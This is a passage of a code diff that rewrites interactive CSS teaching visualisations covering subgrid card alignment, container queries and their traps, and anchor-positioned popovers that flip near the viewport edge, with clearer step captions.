+                    [two(32, 58, 80, 54, "n-out", "n-out", "n-out", "Bodies start 26px apart"),
+                        "Each body follows its own header. One starts at <code>32px</code> and the other at <code>58px</code>: a <code>26px</code> step between the divider lines."],
+                    [two(32, 58, 80, 54, "n-out", "n-out", "n-idle", "margin-top: auto aligns only the footers", true),
+                        "<code>margin-top: auto</code> pushes both footers to the bottom of the stretched cards. The headers and bodies are still misaligned."],
+                    [codeHTML([".tier-card-flex header {", "    block-size: 64px; /* guess */", "}"], { 1: "is-out" }),
+                        "A tempting workaround is a fixed header height. It only works for the text you tested."],
+                    [sketch(170, [[80, 34, 270, 64, "fixed 64px: Pro fits", "n-idle"], [410, 34, 270, 64, "3-line title needs more", "n-out"]], [[380, 20, "Translated or zoomed text"], [545, 120, "text overflows the 64px box"]]),
+                        "A three-line translation or larger text overflows the <code>64px</code> box. A guessed number cannot follow the content."],
+                    [one("What is missing", [["flex sizes along one axis inside one card", "is-out"], ["no card knows its sibling's header height", "is-out"], ["a shared row track would know it", "is-done"]]),
+                        "The real problem is that the two headers are sized independently. They need to be in the same row track."],
+                    [two(58, 58, 54, 54, "n-done", "n-done", "n-done", "grid-row: span 3 + subgrid", true),
+                        "<b>Conclusion.</b> Flex lays out one card. <code>grid-template-rows: subgrid</code> puts sibling cards on the same row tracks, so their seams line up."],
                 ]);
             }
-            return trace([
-                {
-                    stage: rowHTML("1. Span 3 Parent Tracks", [{ t: ".tier-card { display: grid; grid-row: span 3; grid-template-rows: subgrid }", c: "is-act" }]),
-                    note: "Step 1: Each <code>&lt;article class=\"tier-card\"&gt;</code> claims 3 row tracks from <code>.tier-grid</code> and passes them to its 3 children.",
-                },
-                {
-                    stage: layoutStageSVG(760, 156, "2. Shared Subgrid Tracks Align Header Borders & Body Starts to Exact Y!", [
-                        { x: 80, y: 32, w: 270, h: 48, label: "Pro Header (58px shared)", state: "n-done" },
-                        { x: 80, y: 84, w: 270, h: 52, label: "Pro Body starts @ y=58px", state: "n-done" },
-                        { x: 410, y: 32, w: 270, h: 48, label: "Enterprise 2-Line Header (58px)", state: "n-done" },
-                        { x: 410, y: 84, w: 270, h: 52, label: "Enterprise Body starts @ y=58px", state: "n-done" },
-                    ]),
-                    note: "Step 2: Both header bottom borders draw one continuous horizontal line across the row at <code>58px</code>!",
-                },
-                {
-                    stage: rowHTML("3. Responsive Wrapping", [{ t: "When cards wrap onto Row 2 on tablet, Row 2 cards share their OWN 3 tracks!", c: "is-done" }]),
-                    note: "Step 3: Implicit row tracks size per wrapped visual row automatically — zero media-query height tuning needed.",
-                },
-                {
-                    stage: rowHTML("Child Count Reminder", [{ t: "Keep exactly 3 direct wrapper children (<header>, .tier-body, <footer>) matching span 3", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> <code>subgrid</code> delivers content-driven cross-card alignment while keeping clean semantic card markup.",
-                },
+            const code = (marks) => codeHTML([".tier-card {", "    display: grid;", "    grid-row: span 3;", "    grid-template-rows: subgrid;", "    row-gap: 0.75rem;", "}"], marks);
+            return pairs([
+                [one("Markup: three direct children per card", [["<header> title", ""], ['<div class="tier-body"> description', ""], ["<footer> price", ""]]),
+                    "Both cards have the same three parts: header, body and footer. The goal is to line them up across cards."],
+                [code({ 2: "is-act" }),
+                    "<code>grid-row: span 3</code> makes each card occupy three row tracks of <code>.tier-grid</code>."],
+                [code({ 1: "is-done", 2: "is-done", 3: "is-act" }),
+                    "<code>grid-template-rows: subgrid</code> hands those three parent tracks to the card's children, so they no longer get private rows."],
+                [two(58, 58, 0, 0, "n-done", "n-act", "", "Row 1 = tallest header"),
+                    `Row 1 is sized from both headers. <code>${ent}</code> needs <code>58px</code>, so the <code>${pro}</code> header track is <code>58px</code> too.`],
+                [two(58, 58, 54, 54, "n-done", "n-done", "n-done", "Both bodies start at 58px"),
+                    "Both bodies start at <code>58px</code>, and the header borders form one continuous line."],
+                [two(58, 58, 54, 54, "n-idle", "n-idle", "n-idle", "Row 3 = footers", true),
+                    "The third track holds both footers, so the prices share one baseline with no <code>margin-top: auto</code> trick."],
+                [sketch(150, [[80, 34, 290, 40, "row group 1: cards 1 and 2", "n-done"], [80, 96, 290, 40, "row group 2: card 3", "n-act"]], [[380, 20, "auto-fit wraps on a narrow screen"], [390, 118, "gets its OWN 3 tracks", "start"]]),
+                    "When <code>auto-fit</code> wraps a card onto a new row, that row gets its own three implicit tracks. No media query is needed."],
+                [one("Keep in mind", [["span 3 must match exactly 3 direct children", "is-act"], ["row-gap on the card overrides the parent gap", "is-done"], ["content sets the heights, not fixed pixels", "is-done"]]),
+                    "<b>Conclusion.</b> <code>subgrid</code> aligns cards from their real content while each card keeps its own semantic markup."],
             ]);
         },
     };
 
     VIZ["t28-container-queries"] = {
         title: "@container (inline-size) vs Viewport @media on a 1440px Desktop Screen",
-        legend: [["lg-done", "fits actual slot cleanly"], ["lg-out", "crushed by viewport @media"]],
+        legend: [["lg-done", "layout fits its slot"], ["lg-out", "crushed layout"], ["lg-act", "being evaluated"]],
         options: [
             { value: "container", label: "@container episode (inline-size >= 24rem)" },
             { value: "media", label: "Viewport @media (width >= 48rem) on 1440px Screen" },
         ],
         build(opt = "container") {
+            const slots = (l1, s1, l2, s2, l3, s3, cap) =>
+                sketch(150, [[24, 38, 300, 64, l1, s1], [338, 38, 230, 64, l2, s2], [582, 38, 154, 64, l3, s3]],
+                    [[380, 20, cap], [174, 124, "hero slot 760px"], [453, 124, "grid slot 440px"], [659, 124, "sidebar 260px"]]);
             if (opt === "media") {
-                return trace([
-                    {
-                        stage: rowHTML("Window Size", [{ t: "Desktop viewport = 1440px >= 768px -> @media forces ALL cards horizontal!", c: "is-act" }]),
-                        note: "<code>@media (width &gt;= 48rem)</code> only sees the <code>1440px</code> browser window — it cannot see narrow sidebars!",
-                    },
-                    {
-                        stage: layoutStageSVG(760, 150, "1440px Window: Main Feed (860px) OK, Sidebar (260px) CRUSHED!", [
-                            { x: 32, y: 34, w: 460, h: 92, label: "Main Feed Card (860px): 2-col split fits", state: "n-done" },
-                            { x: 512, y: 34, w: 216, h: 92, label: "Sidebar (260px): 140px img + 120px crushed 1-word column!", state: "n-out" },
-                        ]),
-                        note: "Inside the <code>260px</code> right sidebar, forcing a 2-column horizontal split leaves only <code>90px</code> for wrapped 3-letter title fragments!",
-                    },
-                    {
-                        stage: rowHTML("Prop Workaround Debt", [{ t: "Developers add <EpisodeCard forceCompact={isInSidebar} /> prop coupling", c: "is-out" }]),
-                        note: "Components lose modularity when callers must manually tell them how wide their parent slot is.",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "Put container: episode / inline-size on slot wrapper and use @container!", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Reserve <code>@media</code> for outer page shells; use <code>@container</code> for reusable drop-anywhere components.",
-                    },
+                return pairs([
+                    [slots("card", "n-idle", "card", "n-idle", "card", "n-idle", "1440px window, one card component, three places"),
+                        "The same card is used in a <code>760px</code> hero, a <code>440px</code> grid cell and a <code>260px</code> sidebar."],
+                    [codeHTML(["@media (width >= 48rem) {", "    .episode-card { grid-template-columns: 140px minmax(0, 1fr); }", "}"], { 0: "is-act" }),
+                        "The card uses a media query. <code>48rem</code> is <code>768px</code>, measured on the browser window."],
+                    [one("Evaluate the query", [["viewport width = 1440px", ""], ["1440px >= 768px is true", "is-act"], ["the rule applies to EVERY card on the page", "is-out"]]),
+                        "The window is <code>1440px</code>, so the query is true. It cannot ask how wide any one slot is."],
+                    [slots("2 columns: fits", "n-done", "2 columns: fits", "n-done", "2 columns", "n-act", "All cards switch together"),
+                        "The hero and the grid cell have enough room for two columns. The sidebar is forced into the same layout."],
+                    [sketch(150, [[200, 38, 176, 70, "image 140px", "n-act"], [388, 38, 92, 70, "title", "n-out"]], [[340, 20, "Inside the 260px sidebar"], [496, 78, "about 74px left for text", "start"]]),
+                        "In <code>260px</code>, the <code>140px</code> image, the gap and the padding leave only about <code>74px</code>. The title breaks into tiny pieces."],
+                    [codeHTML(['<EpisodeCard forceCompact={isInSidebar} />'], { 0: "is-out" }),
+                        "A common patch is a prop that tells the card where it is. Every caller must now remember it."],
+                    [one("Where @media is still right", [["page shell: sidebar on or off", "is-done"], ["user settings: prefers-reduced-motion", "is-done"], ["a reusable card inside a slot", "is-out"]]),
+                        "Media queries are correct for things that depend on the screen or the user. A card's space depends on its slot."],
+                    [slots("@container", "n-done", "@container", "n-done", "compact stack", "n-done", "Each card asks its own slot"),
+                        "<b>Conclusion.</b> Use <code>@media</code> for the page shell and <code>@container</code> for components that can be dropped anywhere."],
                 ]);
             }
-            return trace([
-                {
-                    stage: rowHTML("1. Outer Slot Wrapper", [{ t: ".episode-slot { container: episode / inline-size } (wraps .episode-card)", c: "is-act" }]),
-                    note: "Step 1: Declare <code>inline-size</code> containment on <code>.episode-slot</code> (remember: a container cannot query itself, and block height still grows naturally!).",
-                },
-                {
-                    stage: layoutStageSVG(760, 156, "2. ONE Component Markup -> 3 Simultaneous Layouts on Same 1440px Page!", [
-                        { x: 28, y: 34, w: 280, h: 100, label: "Hero Slot (760px >= 42rem): Showcase + Summary!", state: "n-done" },
-                        { x: 322, y: 34, w: 224, h: 100, label: "Grid Slot (440px >= 24rem): 2-Col Split!", state: "n-done" },
-                        { x: 560, y: 34, w: 172, h: 100, label: "Sidebar (260px < 24rem): Compact Stack!", state: "n-done" },
-                    ]),
-                    note: "Step 2: Each instance queries its own <code>.episode-slot</code> inline width and picks showcase, 2-col split, or compact stack independently!",
-                },
-                {
-                    stage: rowHTML("3. Fluid cqi Heading", [{ t: "font-size: clamp(1rem, 3.5cqi + 0.5rem, 1.5rem) -> scales with SLOT width!", c: "is-done" }]),
-                    note: "Step 3: <code>3.5cqi</code> scales typography smoothly proportional to the card's own container width rather than <code>vw</code>.",
-                },
-                {
-                    stage: rowHTML("Zero Props Needed", [{ t: "Drop <EpisodeCard /> into any drawer, modal, rail, or feed untouched", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Named <code>inline-size</code> containers plus <code>@container</code> and <code>cqi</code> units make UI components genuinely self-contained.",
-                },
+            return pairs([
+                [slots("card", "n-idle", "card", "n-idle", "card", "n-idle", "1440px window, one card component, three places"),
+                    "The same card markup is placed in a <code>760px</code> hero, a <code>440px</code> grid cell and a <code>260px</code> sidebar."],
+                [codeHTML([".episode-slot {", "    container: episode / inline-size;", "}"], { 1: "is-act" }),
+                    "The wrapper becomes a query container named <code>episode</code>. Only its width is contained, so its height still grows with the content."],
+                [slots("760px", "n-act", "440px", "n-act", "260px", "n-act", "Each card measures its own slot"),
+                    "Each card now looks up to its nearest <code>episode</code> container. Three cards give three different widths."],
+                [slots("compact stack", "n-idle", "compact stack", "n-idle", "compact stack", "n-done", "Base styles: below 24rem (384px)"),
+                    "The base style is a vertical stack. The <code>260px</code> sidebar matches no query and stays stacked."],
+                [slots("2 columns", "n-done", "2 columns", "n-done", "compact stack", "n-done", "inline-size >= 24rem (384px)"),
+                    "<code>@container episode (inline-size &gt;= 24rem)</code> is true for <code>760px</code> and <code>440px</code>. Both become a two-column row."],
+                [slots("wide + summary", "n-done", "2 columns", "n-done", "compact stack", "n-done", "inline-size >= 42rem (672px)"),
+                    "Only the <code>760px</code> hero passes <code>42rem</code>. It gets a <code>240px</code> image and shows the summary."],
+                [one("font-size: clamp(1rem, 3.5cqi + 0.5rem, 1.5rem)", [["hero 760px: 34.6px, clamped to 24px", "is-act"], ["grid 440px: 23.4px", "is-done"], ["sidebar 260px: 17.1px", "is-done"]]),
+                    "<code>1cqi</code> is <code>1%</code> of the slot width, so the title size follows the slot, not the window."],
+                [one("Also available", [["@container style(--variant: featured)", "is-act"], ["a container cannot style itself", "is-cmp"], ["no size props on <EpisodeCard />", "is-done"]]),
+                    "<b>Conclusion.</b> A named <code>inline-size</code> container plus <code>@container</code> and <code>cqi</code> make a component fit any slot without extra props."],
             ]);
         },
     };
 
     VIZ["q28-container-card"] = {
         title: "Avoiding Two Classic @container Traps: Self-Query & size Height Collapse",
-        legend: [["lg-out", "0px collapse / dead query"], ["lg-done", "auto-height + live slot query"]],
+        legend: [["lg-out", "collapsed or dead rule"], ["lg-done", "working layout"], ["lg-act", "being checked"]],
         options: [
             { value: "slot", label: "Optimal: Outer .episode-slot (inline-size) -> Inner .episode-card" },
             { value: "self-bug", label: "Baseline Bug: container-type: size + Self-Targeting Rule" },
         ],
         build(opt = "slot") {
+            const nest = (slot, ss, card, cs, cap, w = 460) =>
+                sketch(170, [[380 - w / 2, 34, w, 34, slot, ss], [380 - w / 2 + 20, 90, w - 40, 56, card, cs]], [[380, 20, cap]]);
             if (opt === "self-bug") {
-                return trace([
-                    {
-                        stage: rowHTML("Bug 1: 2D Containment", [{ t: ".episode-card { container-type: size } -> auto height collapses to 0px!", c: "is-out" }]),
-                        note: "<code>container-type: size</code> enables block-height containment, ignoring child height and collapsing auto-sized cards to <code>0px</code> tall!",
-                    },
-                    {
-                        stage: rowHTML("Bug 2: Self-Query", [{ t: "@container (min-width: 24rem) { .episode-card { ... } } -> MATCHES 0 NODES!", c: "is-out" }]),
-                        note: "To prevent infinite resize loops, <code>@container</code> only searches <b>descendants</b> of the container — never the container element itself!",
-                    },
-                    {
-                        stage: rowHTML("Bug 3: Unflexed Flex Child", [{ t: "Flex item with inline-size containment & flex: 0 1 auto collapses to 0px wide!", c: "is-out" }]),
-                        note: "Inline-size containment reports <code>0px</code> intrinsic width unless given extrinsic sizing (<code>flex: 1</code> or Grid cell stretch).",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "Put container-type: inline-size on outer slot wrapper & style inner .card", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Never use <code>container-type: size</code> on auto-height cards, and always query from an outer slot wrapper.",
-                    },
+                const code = (marks) => codeHTML([".episode-card-bug {", "    container-type: size;", "}", "@container (min-width: 24rem) {", "    .episode-card-bug { display: flex; }", "}"], marks);
+                return pairs([
+                    [code({}),
+                        "One element is meant to be both the query container and the card that changes layout."],
+                    [code({ 1: "is-act" }),
+                        "<code>container-type: size</code> contains both width and height. The browser must size the box without looking at its children."],
+                    [sketch(130, [[180, 34, 400, 14, "", "n-out"]], [[380, 20, ".episode-card-bug with auto height"], [380, 74, "content height = 0px; only padding and border remain"], [380, 96, "the title and text spill out"]]),
+                        "With <code>height: auto</code>, the content counts as <code>0px</code> tall. The card collapses and its content spills over what follows."],
+                    [code({ 3: "is-act", 4: "is-act" }),
+                        "Next the query. <code>@container</code> looks for a container among the <b>ancestors</b> of the element being styled."],
+                    [nest("no ancestor container found", "n-out", ".episode-card-bug cannot query itself", "n-out", "The rule never matches"),
+                        "The card has no ancestor container, and it does not count itself. <code>display: flex</code> is never applied."],
+                    [one("Why the rule exists", [["card >= 24rem, so shrink the card", "is-act"], ["card < 24rem, so the rule turns off", "is-act"], ["card grows again: endless loop", "is-out"]]),
+                        "If an element could restyle itself from its own width, the layout could flip back and forth forever."],
+                    [one("A third trap", [["slot is a flex item with flex: 0 1 auto", ""], ["inline-size containment: content width counts as 0", "is-act"], ["the slot collapses to 0px wide", "is-out"]]),
+                        "A container cannot get its width from its own content. Give it one from outside, such as <code>flex: 1</code> or a grid cell."],
+                    [nest(".episode-slot: inline-size", "n-done", ".episode-card: styled by the query", "n-done", "Fix: split the two jobs"),
+                        "<b>Conclusion.</b> Put <code>container-type: inline-size</code> on an outer slot and style an inner card. Avoid <code>size</code> on auto-height boxes."],
                 ]);
             }
-            return trace([
-                {
-                    stage: rowHTML("1. Extrinsic Slot", [{ t: ".episode-slot { container: episode / inline-size } (stretched in Grid cell)", c: "is-done" }]),
-                    note: "Step 1: Grid cell gives <code>.episode-slot</code> extrinsic width while <code>inline-size</code> lets vertical height grow naturally with content.",
-                },
-                {
-                    stage: rowHTML("2. Descendant Target", [{ t: "@container episode (inline-size >= 24rem) { .episode-card { ... } }", c: "is-done" }]),
-                    note: "Step 2: Inner <code>.episode-card</code> is a descendant of <code>.episode-slot</code>, so every <code>@container episode</code> rule matches cleanly.",
-                },
-                {
-                    stage: rowHTML("3. Breakpoint 1 (24rem)", [{ t: "384px..671px -> 140px thumbnail beside title (summary hidden)", c: "is-done" }]),
-                    note: "Step 3: Medium slots render a clean 2-column horizontal row.",
-                },
-                {
-                    stage: rowHTML("4. Breakpoint 2 (42rem)", [{ t: ">= 672px -> 240px thumbnail + full transcript summary + fluid cqi title", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Separating the outer query slot from the inner styled card avoids every containment pitfall.",
-                },
+            return pairs([
+                [nest("div.episode-slot", "n-idle", "article.episode-card", "n-idle", "Two elements, two jobs"),
+                    "The outer <code>.episode-slot</code> will be measured. The inner <code>.episode-card</code> will be restyled."],
+                [nest("container: episode / inline-size", "n-act", "article.episode-card", "n-idle", "Only the slot's width is contained"),
+                    "The slot is stretched by its grid cell, so it has a width from outside. Its height still grows with the card."],
+                [nest("container: episode / inline-size", "n-done", "@container episode targets this descendant", "n-act", "The query looks upward"),
+                    "The card is a descendant of the slot, so <code>@container episode (...)</code> can match it."],
+                [nest("slot 260px", "n-act", "compact stack, summary hidden", "n-done", "Below 24rem (384px)", 280),
+                    "At <code>260px</code> no query matches. The card keeps its stacked base style."],
+                [nest("slot 440px", "n-act", "140px image beside the title", "n-done", "At least 24rem (384px)", 420),
+                    "At <code>440px</code> the <code>24rem</code> rule matches and the card becomes two columns."],
+                [nest("slot 760px", "n-act", "240px image + title + summary", "n-done", "At least 42rem (672px)", 700),
+                    "At <code>760px</code> the <code>42rem</code> rule also matches: a <code>240px</code> image and a visible summary."],
+                [one("Title scales with the slot", [["clamp(1rem, 3.5cqi + 0.5rem, 1.5rem)", "is-act"], ["260px slot: 17.1px", "is-done"], ["760px slot: capped at 24px", "is-done"]]),
+                    "<code>cqi</code> units read the same container, so the title grows with the slot and stops at <code>1.5rem</code>."],
+                [nest("outer slot: measured", "n-done", "inner card: styled", "n-done", "No self-query, no collapse"),
+                    "<b>Conclusion.</b> Separating the query container from the styled card avoids the self-query and the height-collapse traps."],
             ]);
         },
     };
 
     VIZ["t29-anchor-positioning"] = {
         title: "CSS Anchor Positioning & Viewport Collision Flipping (flip-block)",
-        legend: [["lg-act", "measuring viewport fit"], ["lg-done", "collision-free Top-Layer placement"], ["lg-out", "would clip bottom!"]],
+        legend: [["lg-act", "anchor / checking the fit"], ["lg-done", "menu fits the viewport"], ["lg-out", "would clip at the bottom"]],
         build() {
-            return trace([
-                {
-                    stage: layoutStageSVG(760, 150, "Scroll Top (Anchor @ y = 100..140px in 800px Viewport)", [
-                        { x: 280, y: 34, w: 200, h: 34, label: "Anchor (--user-btn)", state: "n-act" },
-                        { x: 280, y: 74, w: 200, h: 54, label: "Popover @ block-end (y = 148..308 <= 800px)", state: "n-done" },
-                    ]),
-                    note: "Case 1 (Room below): <code>140 + 8 + 160 = 308px &lt;= 800px</code> — menu opens cleanly below <code>--user-btn</code> matching <code>anchor-size(width)</code>.",
-                },
-                {
-                    stage: layoutStageSVG(760, 150, "Scrolled Near Bottom (Anchor @ y = 700..740px in 800px Viewport)", [
-                        { x: 280, y: 68, w: 200, h: 34, label: "Anchor (--user-btn @ y=700..740)", state: "n-act" },
-                        { x: 280, y: 108, w: 200, h: 32, label: "block-end (748..908px > 800px OVERFLOW!)", state: "n-out" },
-                    ]),
-                    note: "Case 2 (Collision!): Placing the <code>160px</code> menu below <code>740px</code> reaches <code>908px</code>, clipping <code>108px</code> off the bottom of the screen!",
-                },
-                {
-                    stage: layoutStageSVG(760, 150, "position-try-fallbacks: flip-block -> Flips Above Anchor Automatically!", [
-                        { x: 280, y: 30, w: 200, h: 54, label: "Flipped to block-start (y = 532..692px)!", state: "n-done" },
-                        { x: 280, y: 90, w: 200, h: 34, label: "Anchor (--user-btn @ y=700..740)", state: "n-act" },
-                    ]),
-                    note: "Engine evaluates <code>position-try-fallbacks: flip-block</code> natively on the layout/compositor pass and flips above to <code>y = 532px</code>!",
-                },
-                {
-                    stage: rowHTML("Zero Main-Thread JS", [{ t: "0 scroll listeners", c: "is-done" }, { t: "0 ResizeObservers", c: "is-done" }, { t: "anchor-scope isolates list rows", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Pairing Top-Layer <code>[popover]</code> with <code>anchor-name</code> and <code>position-try-fallbacks: flip-block</code> replaces 15 KB JS positioning libraries.",
-                },
+            /* 800px viewport drawn at 0.4 scale, top edge at y=30 */
+            const view = (anchorY, menu, cap) => {
+                const y = (v) => 30 + v * 0.4;
+                const boxes = [[280, y(anchorY), 200, 24, "--user-btn", "n-act"]];
+                const caps = [[380, 18, cap], [120, 40, "y = 0"], [120, y(800), "y = 800px"]];
+                if (menu) {
+                    boxes.push([280, y(menu[0]), 200, (menu[1] - menu[0]) * 0.4, menu[2], menu[3]]);
+                    caps.push([496, y(menu[0]) + 36, `menu y = ${menu[0]}..${menu[1]}px`, "start"]);
+                }
+                return svgHTML(
+                    760,
+                    420,
+                    bandHTML(60, 26, 640, 328, "") +
+                    boxes.map((b) => boxHTML(b[0], b[1], b[2], b[3], b[4], b[5])).join("") +
+                    caps.map((c) => capHTML(c[0], c[1], c[2], c[3] || "middle")).join("")
+                );
+            };
+            return pairs([
+                [view(100, null, "A button and a popover menu that must follow it"),
+                    "The menu is a <code>[popover]</code> in the Top Layer, so no parent can clip it. By itself it opens in the middle of the screen."],
+                [codeHTML([".trigger { anchor-name: --user-btn; }", ".menu {", "    position: fixed;", "    position-anchor: --user-btn;", "}"], { 0: "is-act", 3: "is-act" }),
+                    "Two declarations tether them: <code>anchor-name</code> on the button and <code>position-anchor</code> on the menu."],
+                [codeHTML([".menu {", "    position-area: block-end span-inline-end;", "    min-inline-size: anchor-size(width);", "}"], { 1: "is-act" }),
+                    "<code>position-area</code> picks a cell of a 3x3 grid around the button: below it, left edges aligned. <code>anchor-size(width)</code> matches the button width."],
+                [view(100, [148, 308, "menu (160px tall)", "n-done"], "Page at the top: room below"),
+                    "The button spans <code>y = 100..140</code>. With an <code>8px</code> margin the menu ends at <code>140 + 8 + 160 = 308px</code>, inside <code>800px</code>."],
+                [view(700, null, "After scrolling: the button is near the bottom"),
+                    "The user scrolls and the button is now at <code>y = 700..740</code>. The menu is tethered to it, so the browser must choose where to draw it now."],
+                [view(700, [748, 908, "overflows!", "n-out"], "Below would not fit"),
+                    "Below the button the menu would end at <code>908px</code>, <code>108px</code> past the bottom of the viewport."],
+                [codeHTML([".menu {", "    position-try-fallbacks: flip-block;", "}"], { 1: "is-act" }),
+                    "<code>position-try-fallbacks: flip-block</code> gives the browser a second choice: mirror the placement to the other side of the anchor."],
+                [view(700, [532, 692, "flipped above", "n-done"], "flip-block: the menu moves above the button"),
+                    "The menu now ends <code>8px</code> above the button, at <code>692px</code>, and starts at <code>532px</code>. It fits."],
+                [one("Done by the layout engine", [["0 scroll listeners", "is-done"], ["0 ResizeObservers", "is-done"], ["no getBoundingClientRect() calls", "is-done"]]),
+                    "<b>Conclusion.</b> <code>anchor-name</code>, <code>position-anchor</code> and <code>flip-block</code> tether a Top Layer menu and keep it on screen without positioning JavaScript."],
             ]);
         },
     };
 
     VIZ["q29-anchor-flip"] = {
         title: "Top-Layer Combobox: Resetting UA margin: auto & Scoping Repeated Anchors",
-        legend: [["lg-out", "UA margin:auto / duplicate anchor bug"], ["lg-done", "tethered, width-matched & scoped"]],
+        legend: [["lg-out", "wrong position"], ["lg-done", "tethered and fitting"], ["lg-act", "current declaration"]],
         options: [
             { value: "clean", label: "Optimal: margin: 0 + anchor-size(width) + flip-block" },
             { value: "ua-bug", label: "Baseline Bug: Unreset UA margin: auto on [popover]" },
         ],
         build(opt = "clean") {
+            const view = (btnY, menu, cap) => {
+                const boxes = [[60, btnY, 240, 32, "Select Region button", "n-act"]];
+                if (menu) boxes.push(menu);
+                return sketch(250, boxes, [[380, 18, cap], [60, 244, "bottom edge of the viewport", "start"]]);
+            };
             if (opt === "ua-bug") {
-                return trace([
-                    {
-                        stage: rowHTML("Hidden UA Rule", [{ t: "[popover] { position: fixed; inset: 0; margin: auto } (User-Agent default!)", c: "is-act" }]),
-                        note: "Browser User-Agent CSS sets <code>inset: 0; margin: auto;</code> so unanchored popovers center in the viewport.",
-                    },
-                    {
-                        stage: rowHTML("Author Anchor Rule", [{ t: ".region-menu { position-anchor: --region-btn; top: anchor(bottom) }", c: "is-out" }]),
-                        note: "Setting <code>top: anchor(bottom)</code> without resetting <code>margin: 0; inset: auto;</code> leaves UA <code>margin: auto</code> active!",
-                    },
-                    {
-                        stage: rowHTML("Visual Defect", [{ t: "Menu floats centered horizontally instead of snapping to trigger's left edge!", c: "is-out" }]),
-                        note: "Leftover UA <code>margin: auto</code> and <code>right: 0; bottom: 0</code> pull the menu away from the anchor button.",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "Always reset margin: 0; inset: auto; when tethering Top-Layer [popover]!", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Resetting UA centering defaults is mandatory whenever positioning a Top-Layer <code>[popover]</code> via <code>anchor()</code>.",
-                    },
+                const rule = (marks) => codeHTML([".region-menu {", "    position: fixed;", "    position-anchor: --region-btn;", "    top: anchor(bottom);", "    left: anchor(left);", "    /* margin and inset not reset */", "}"], marks);
+                return pairs([
+                    [view(40, null, "Goal: open the list right under the button"),
+                        "The <code>[popover]</code> list should open under the left edge of the button."],
+                    [codeHTML(["/* browser default */", "[popover] {", "    position: fixed;", "    inset: 0;", "    margin: auto;", "}"], { 3: "is-act", 4: "is-act" }),
+                        "The browser already styles every popover with <code>inset: 0; margin: auto</code>, which centers it in the viewport."],
+                    [rule({ 3: "is-act", 4: "is-act" }),
+                        "The author rule overrides <code>top</code> and <code>left</code> with anchor values."],
+                    [one("Cascade result", [["top: anchor(bottom)  (author)", "is-done"], ["left: anchor(left)  (author)", "is-done"], ["right: 0; bottom: 0  (still UA)", "is-out"], ["margin: auto  (still UA)", "is-out"]]),
+                        "Only two of the four insets changed. <code>right: 0</code>, <code>bottom: 0</code> and <code>margin: auto</code> are still active."],
+                    [view(40, [300, 120, 220, 50, "menu centered in leftover", "n-out"], "margin: auto centers the box again"),
+                        "<code>margin: auto</code> centers the menu in the space between the anchor edges and the viewport edges. It floats away from the button."],
+                    [one("Why it is easy to miss", [["the anchor() values are valid and applied", "is-done"], ["no error in the console", "is-cmp"], ["the cause is in the browser's stylesheet", "is-out"]]),
+                        "The author CSS looks correct on its own. Check the computed <code>margin</code> in DevTools to see the leftover <code>auto</code>."],
+                    [codeHTML([".region-menu {", "    margin: 0;", "    inset: auto;", "    top: anchor(bottom);", "    left: anchor(left);", "}"], { 1: "is-act", 2: "is-act" }),
+                        "Reset first: <code>margin: 0</code> and <code>inset: auto</code>, then set the two anchor insets. <code>inset</code> must come before them."],
+                    [view(40, [60, 76, 240, 50, "menu", "n-done"], "After the reset"),
+                        "<b>Conclusion.</b> When you place a <code>[popover]</code> with <code>anchor()</code>, reset the browser's <code>margin</code> and <code>inset</code> defaults."],
                 ]);
             }
-            return trace([
-                {
-                    stage: rowHTML("1. Reset UA Centering", [{ t: ".region-menu { margin: 0; inset: auto; position: fixed }", c: "is-act" }]),
-                    note: "Step 1: Clear User-Agent <code>margin: auto</code> and <code>inset: 0</code> so anchor coordinates have exclusive control.",
-                },
-                {
-                    stage: rowHTML("2. Tether & Match Width", [{ t: "top: calc(anchor(bottom) + 6px); left: anchor(left); min-inline-size: anchor-size(width)", c: "is-done" }]),
-                    note: "Step 2: Combobox menu aligns flush with the button's left edge and matches dynamic trigger width via <code>anchor-size(width)</code>.",
-                },
-                {
-                    stage: rowHTML("3. Collision Fallback", [{ t: "position-try-fallbacks: flip-block -> flips 6px above trigger near bottom edge", c: "is-done" }]),
-                    note: "Step 3: Scrolling near the bottom edge flips the popover above the trigger seamlessly at 120 fps.",
-                },
-                {
-                    stage: rowHTML("4. List Isolation", [{ t: ".user-row { anchor-scope: --row-avatar } prevents 10 rows sharing 1 anchor", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Declarative <code>popover=\"auto\"</code> + CSS Anchor Positioning delivers accessible, collision-aware menus in zero lines of JS.",
-                },
+            const rule = (marks) => codeHTML([".region-menu {", "    margin: 0;", "    inset: auto;", "    top: calc(anchor(bottom) + 6px);", "    left: anchor(left);", "    min-inline-size: anchor-size(width);", "    position-try-fallbacks: flip-block;", "}"], marks);
+            return pairs([
+                [codeHTML(['<button popovertarget="region-popover">eu-central-1</button>', '<div id="region-popover" popover="auto">...</div>'], { 0: "is-act" }),
+                    "HTML opens the list: <code>popovertarget</code> and <code>popover=\"auto\"</code> give Top Layer and light dismiss without JavaScript."],
+                [rule({ 1: "is-act", 2: "is-act" }),
+                    "Clear the browser's popover defaults <code>margin: auto</code> and <code>inset: 0</code>, so the anchor values decide the position."],
+                [view(40, [60, 78, 180, 50, "menu", "n-done"], "top = anchor(bottom) + 6px, left = anchor(left)"),
+                    "The list opens <code>6px</code> below the button with their left edges aligned."],
+                [view(40, [60, 78, 240, 50, "menu: same width", "n-done"], "min-inline-size: anchor-size(width)"),
+                    "<code>anchor-size(width)</code> makes the list at least as wide as the button, even when the button label changes."],
+                [view(196, [60, 234, 240, 16, "", "n-out"], "Button near the bottom: no room below"),
+                    "Near the bottom edge the list below the button would run off the screen."],
+                [view(196, [60, 140, 240, 50, "menu flipped above", "n-done"], "position-try-fallbacks: flip-block"),
+                    "<code>flip-block</code> mirrors the placement: the list now sits <code>6px</code> above the button."],
+                [one("Fallback and repeated anchors", [["@supports (anchor-name: --a): older browsers keep a centered popover", "is-act"], [".user-row { anchor-scope: --row-avatar }", "is-act"], ["each row's card finds its own avatar", "is-done"]]),
